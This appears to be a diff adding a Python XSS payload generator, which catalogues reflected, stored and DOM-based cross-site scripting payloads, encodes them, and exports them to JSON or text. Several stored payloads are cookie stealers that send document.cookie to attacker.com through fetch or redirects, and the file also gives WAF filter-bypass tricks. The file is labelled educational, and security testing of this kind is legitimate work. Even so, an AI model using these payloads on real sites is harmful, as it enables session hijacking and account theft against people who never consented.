@@ -1,0 +1,257 @@
+#!/usr/bin/env python3
+"""
+XSS Module - Payload Generation
+Generates educational XSS payload templates for learning purposes
+"""
+
+import json
+import base64
+import urllib.parse
+from datetime import datetime
+
+class XSSGenerator:
+    """XSS Payload Generator Class"""
+    
+    def __init__(self):
+        """Initialize with payload templates"""
+        
+        self.payloads = {
+            'reflected': {
+                'html': [
+                    {
+                        'payload': "<script>alert('Reflected XSS')</script>",
+                        'description': 'Basic script tag injection',
+                        'severity': 'High'
+                    },
+                    {
+                        'payload': "<img src=x onerror=alert('XSS')>",
+                        'description': 'Image tag with onerror event',
+                        'severity': 'High'
+                    },
+                    {
+                        'payload': "<svg onload=alert('XSS')>",
+                        'description': 'SVG tag with onload event',
+                        'severity': 'High'
+                    }
+                ],
+                'attribute': [
+                    {
+                        'payload': '" onload="alert(\'XSS\')',
+                        'description': 'Break out of attribute with onload',
+                        'severity': 'High'
+                    },
+                    {
+                        'payload': '" onfocus="alert(\'XSS\')" autofocus="',
+                        'description': 'Onfocus with autofocus attribute',
+                        'severity': 'High'
+                    }
+                ],
+                'javascript': [
+                    {
+                        'payload': '\'; alert(\'XSS\'); //',
+                        'description': 'Break out of string with semicolon',
+                        'severity': 'High'
+                    },
+                    {
+                        'payload': '\"; alert(\'XSS\'); //',
+                        'description': 'Break out with double quotes',
+                        'severity': 'High'
+                    }
+                ]
+            },
+            'stored': {
+                'html': [
+                    {
+                        'payload': "<script>fetch('http://attacker.com?c='+document.cookie)</script>",
+                        'description': 'Cookie stealer using fetch API',
+                        'severity': 'Critical'
+                    },
+                    {
+                        'payload': "<img src=x onerror='location=\"http://attacker.com?c=\"+document.cookie'>",
+                        'description': 'Cookie stealer using image error',
+                        'severity': 'Critical'
+                    }
+                ],
+                'attribute': [
+                    {
+                        'payload': '" onfocus="fetch(\'http://attacker.com?c=\'+document.cookie)" autofocus="',
+                        'description': 'Attribute-based cookie stealer',
+                        'severity': 'Critical'
+                    }
+                ],
+                'javascript': [
+                    {
+                        'payload': '\'; fetch(\'http://attacker.com?c=\'+document.cookie); //',
+                        'description': 'JS context cookie stealer',
+                        'severity': 'Critical'
+                    }
+                ]
+            },
+            'dom': {
+                'html': [
+                    {
+                        'payload': "<img src=x onerror=alert(document.domain)>",
+                        'description': 'DOM-based XSS showing domain',
+                        'severity': 'High'
+                    },
+                    {
+                        'payload': "#<script>alert('DOM XSS')</script>",
+                        'description': 'Hash fragment injection',
+                        'severity': 'High'
+                    }
+                ],
+                'attribute': [
+                    {
+                        'payload': '" onload="alert(document.domain)',
+                        'description': 'DOM attribute injection',
+                        'severity': 'High'
+                    }
+                ],
+                'javascript': [
+                    {
+                        'payload': 'javascript:alert(document.domain)',
+                        'description': 'JavaScript protocol handler',
+                        'severity': 'High'
+                    }
+                ]
+            }
+        }
+        
+        self.bypass_techniques = {
+            'case_manipulation': {
+                'original': '<script>alert("XSS")</script>',
+                'bypassed': '<ScRiPt>alert("XSS")</sCrIpT>',
+                'explanation': 'Many WAFs use case-sensitive regex. Mixed case can bypass simple filters.'
+            },
+            'tag_switching': {
+                'original': '<script>alert("XSS")</script>',
+                'bypassed': '<img src=x onerror=alert("XSS")>',
+                'explanation': 'If <script> is blocked, use alternative tags with event handlers.'
+            }
+        }
+    
+    def generate(self, xss_type=None, context=None, encoding=None, include_bypass=False, include_explanation=False):
+        """Generate XSS payloads based on parameters"""
+        results = []
+        
+        types_to_generate = [xss_type] if xss_type else ['reflected', 'stored', 'dom']
+        
+        for xss_t in types_to_generate:
+            if xss_t not in self.payloads:
+                continue
+            
+            contexts_to_use = [context] if context else self.payloads[xss_t].keys()
+            
+            for ctx in contexts_to_use:
+                if ctx not in self.payloads[xss_t]:
+                    continue
+                
+                for payload_dict in self.payloads[xss_t][ctx]:
+                    result = {
+                        'type': xss_t,
+                        'context': ctx,
+                        'original': payload_dict['payload'],
+                        'encoded': self._encode(payload_dict['payload'], encoding) if encoding else payload_dict['payload'],
+                        'description': payload_dict['description'],
+                        'severity': payload_dict['severity'],
+                        'encoding_used': encoding if encoding else 'none'
+                    }
+                    results.append(result)
+        
+        if include_bypass:
+            for technique, details in self.bypass_techniques.items():
+                bypass_result = {
+                    'type': 'bypass_technique',
+                    'context': 'general',
+                    'technique': technique,
+                    'original': details['original'],
+                    'bypassed': details['bypassed'],
+                    'explanation': details['explanation'],
+                    'severity': 'Educational'
+                }
+                results.append(bypass_result)
+        
+        return results
+    
+    def _encode(self, payload, method):
+        """Encode payload using specified method"""
+        if method == 'url':
+            return urllib.parse.quote(payload)
+        elif method == 'base64':
+            return base64.b64encode(payload.encode()).decode()
+        elif method == 'hex':
+            return ''.join([f'\\x{ord(c):02x}' for c in payload])
+        return payload
+    
+    def display_cli(self, payloads):
+        """Display payloads in CLI format"""
+        print("\n" + "="*80)
+        print(" "*25 + "🎯 XSS PAYLOAD TEMPLATES")
+        print("="*80 + "\n")
+        
+        regular_payloads = [p for p in payloads if p.get('type') != 'bypass_technique']
+        bypass_payloads = [p for p in payloads if p.get('type') == 'bypass_technique']
+        
+        for idx, p in enumerate(regular_payloads, 1):
+            print(f"[{idx}] Type: {p['type'].upper()} | Context: {p['context'].upper()} | Severity: {p['severity']}")
+            print(f"Description: {p['description']}")
+            print(f"Payload: {p['encoded']}")
+            
+            if p.get('encoding_used') and p['encoding_used'] != 'none':
+                print(f"Encoding: {p['encoding_used'].upper()}")
+            
+            print("-" * 80)
+        
+        if bypass_payloads:
+            print("\n" + "="*80)
+            print(" "*20 + "🔓 WAF BYPASS TECHNIQUES (EDUCATIONAL)")
+            print("="*80 + "\n")
+            
+            for idx, bp in enumerate(bypass_payloads, 1):
+                print(f"[B{idx}] Technique: {bp['technique'].replace('_', ' ').title()}")
+                print(f"Original:  {bp['original']}")
+                print(f"Bypassed:  {bp['bypassed']}")
+                print(f"Why it works: {bp['explanation']}")
+                print("-" * 80)
+    
+    def export_json(self, payloads, filename='payloads/output/xss_payloads.json'):
+        """Export payloads to JSON file"""
+        output_data = {
+            'generated_at': datetime.now().isoformat(),
+            'tool': 'XSS Payload Generator',
+            'warning': 'FOR EDUCATIONAL AND AUTHORIZED TESTING ONLY',
+            'payload_count': len(payloads),
+            'payloads': payloads
+        }
+        
+        with open(filename, 'w') as f:
+            json.dump(output_data, f, indent=4)
+        
+        print(f"\n✅ Payloads exported to: {filename}")
+    
+    def export_txt(self, payloads, filename='payloads/output/xss_payloads.txt'):
+        """Export payloads to text file"""
+        with open(filename, 'w') as f:
+            f.write("="*80 + "\n")
+            f.write("XSS PAYLOAD CATALOG - EDUCATIONAL USE ONLY\n")
+            f.write(f"Generated: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n")
+            f.write("="*80 + "\n\n")
+            
+            for idx, p in enumerate(payloads, 1):
+                if p.get('type') == 'bypass_technique':
+                    f.write(f"[BYPASS {idx}] {p['technique'].replace('_', ' ').title()}\n")
+                    f.write(f"Original:  {p['original']}\n")
+                    f.write(f"Bypassed:  {p['bypassed']}\n")
+                    f.write(f"Explanation: {p['explanation']}\n")
+                else:
+                    f.write(f"[{idx}] {p['type'].upper()} XSS - {p['context'].upper()} Context\n")
+                    f.write(f"Severity: {p['severity']}\n")
+                    f.write(f"Description: {p['description']}\n")
+                    f.write(f"Payload: {p['encoded']}\n")
+                    
+                    if p.get('encoding_used') and p['encoding_used'] != 'none':
+                        f.write(f"Encoding: {p['encoding_used'].upper()}\n")
+                
+                f.write("-" * 80 + "\n\n")
+        
+        print(f"\n✅ Payloads exported to: {filename}")
